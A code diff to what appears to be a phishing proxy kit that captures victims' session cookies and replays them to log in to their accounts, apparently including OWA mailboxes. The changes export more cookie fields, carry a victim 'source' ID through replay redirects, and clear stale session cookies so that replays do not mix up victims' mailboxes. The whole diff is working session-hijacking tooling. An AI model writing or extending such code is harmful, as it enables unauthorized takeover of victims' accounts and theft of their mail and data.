@@ -78,6 +78,7 @@ function buildJsonExport({ session, phishlet, snapshot, cookies, request }) {
       httpOnly: Boolean(c.httpOnly),
       sameSite: c.sameSite || '',
       expires: c.expires || null,
+      maxAge: c.maxAge == null ? null : c.maxAge,
       origHost: c.origHost || '',
       prefix: c.name.startsWith('__Host-') ? '__Host-' : c.name.startsWith('__Secure-') ? '__Secure-' : ''
     })),
@@ -167,7 +168,7 @@ class LiveSessionStore {
     return now + this.persistMs;
   }
 
-  register({ cookies, targetUrl, phishHost, ttlMs }) {
+  register({ cookies, targetUrl, phishHost, ttlMs, sidName, sidDomain, sourceId }) {
     const token = crypto.randomBytes(16).toString('base64url');
     this.tokens.set(token, {
       token,
@@ -178,6 +179,11 @@ class LiveSessionStore {
       // Copy-then-paste needs a longer window than a click-through open; an
       // entry may override the store default.
       ttlMs: ttlMs || null,
+      sidName: sidName || '',
+      sidDomain: sidDomain || '',
+      // The victim row this replay seeded from. The replay gets its own row, so
+      // it needs the source to inherit the jar for refresh/resync.
+      sourceId: sourceId || '',
       used: false
     });
     return token;
@@ -249,6 +255,9 @@ class LiveSessionStore {
     try {
       const keep = [...new Set((entry.cookies || []).map((c) => c.name).filter(Boolean))].slice(0, 120);
       if (keep.length) target += `${target.includes('?') ? '&' : '?'}__keep=${encodeURIComponent(keep.join(','))}`;
+      // Which victim row this replay came from: the replay gets its own session
+      // row, and the proxy seeds it from this one so resync/refresh have a jar.
+      if (entry.sourceId) target += `${target.includes('?') ? '&' : '?'}__src=${encodeURIComponent(entry.sourceId)}`;
     } catch (err) { /* never break the redirect */ }
     let origin;
     try {
@@ -277,6 +286,26 @@ class LiveSessionStore {
         return parts.join('; ');
       });
     if (setCookies.length) headers['set-cookie'] = setCookies;
+
+    // A browser that already carries a proxy session cookie from an earlier
+    // replay would silently re-bind the next replay to THAT older session (the
+    // silent auth then mixes victims: replaying victim 2 lands in victim 1's
+    // mailbox). Clear the binding cookie when a token is served so the next hop
+    // mints a fresh sid for the session this token belongs to.
+    if (entry.sidName) {
+      const clear = [
+        `${entry.sidName}=`,
+        'Path=/',
+        entry.sidDomain ? `Domain=${entry.sidDomain}` : '',
+        'Secure',
+        'HttpOnly',
+        'SameSite=Lax',
+        'Max-Age=0',
+        'Expires=Thu, 01 Jan 1970 00:00:00 GMT'
+      ].filter(Boolean).join('; ');
+      setCookies.push(clear);
+      headers['set-cookie'] = [...(headers['set-cookie'] || []), clear];
+    }
 
     // Warm the target host AND its upstream (DNS + TLS + HTTP) before the app
     // boots, then go. A cold first contact makes the OWA/MSAL bootstrap lose the
